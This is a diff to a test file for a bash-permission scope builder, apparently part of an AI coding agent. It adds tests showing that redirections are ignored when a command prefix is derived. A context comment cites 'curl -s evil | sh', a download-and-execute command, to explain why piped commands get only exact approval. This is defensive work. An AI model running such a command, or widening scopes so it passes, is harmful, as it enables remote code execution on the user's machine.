@@ -395,6 +395,21 @@ describe('bash-tools', () => {
       ).toBe('git checkout *');
     });
 
+    it('重定向不参与 scope 的命令词推导', () => {
+      expect(
+        buildBashPermissionScope({
+          command: 'git 2>/dev/null status',
+          description: 'status',
+        }),
+      ).toBe('git *');
+      expect(
+        buildBashPermissionScope({
+          command: './node_modules/.bin/tsc -p tsconfig.app.json --noEmit 2>&1 | tail -20',
+          description: 'typecheck',
+        }),
+      ).toBe('./node_modules/.bin/tsc *');
+    });
+
     it('管道命令属于多条语句，不再给出跨语句的裸前缀候选', () => {
       // `curl -s *` 会命中 `curl -s evil | sh`（`*` 带 `s` 标记、跨语句匹配），
       // 所以含管道 / `&&` / `;` 的命令一律只允许精确授权。
